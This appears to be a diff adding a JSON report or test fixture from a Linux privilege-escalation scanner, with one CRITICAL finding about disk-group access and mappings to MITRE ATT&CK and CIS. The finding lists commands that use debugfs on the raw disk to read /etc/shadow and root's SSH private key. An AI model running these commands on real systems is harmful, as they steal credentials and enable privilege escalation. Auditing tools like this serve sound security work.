@@ -1,0 +1,71 @@
+{
+  "os": "linux",
+  "total": 1,
+  "findings": [
+    {
+      "type": "group",
+      "severity": "CRITICAL",
+      "group": "disk",
+      "description": "Disk group allows reading raw disk - full filesystem access",
+      "commands": [
+        "df -h  # find the main disk device (e.g. /dev/sda1)",
+        "debugfs /dev/sda1",
+        "cat /etc/shadow  # inside debugfs prompt",
+        "cat /root/.ssh/id_rsa  # inside debugfs prompt"
+      ],
+      "primary_command": [],
+      "other_commands": [
+        "df -h  # find the main disk device (e.g. /dev/sda1)",
+        "debugfs /dev/sda1",
+        "cat /etc/shadow  # inside debugfs prompt",
+        "cat /root/.ssh/id_rsa  # inside debugfs prompt"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1078 - Valid Accounts",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 1,
+    "modules_total": 30,
+    "modules_matched": 3,
+    "modules_without_section": [
+      "sudo",
+      "sudo_cve",
+      "suid",
+      "capabilities",
+      "doas",
+      "cron",
+      "writable_cron",
+      "writable_passwd",
+      "shadow_readable",
+      "path_hijack",
+      "pythonpath",
+      "ld_preload",
+      "nfs",
+      "systemd_service",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "credentials",
+      "wildcard_injection",
+      "motd_writable",
+      "tmux_socket",
+      "service_binary",
+      "ssh_keys",
+      "screen_exploit",
+      "writable_cron_d",
+      "writable_exec_script",
+      "kernel_exploit"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
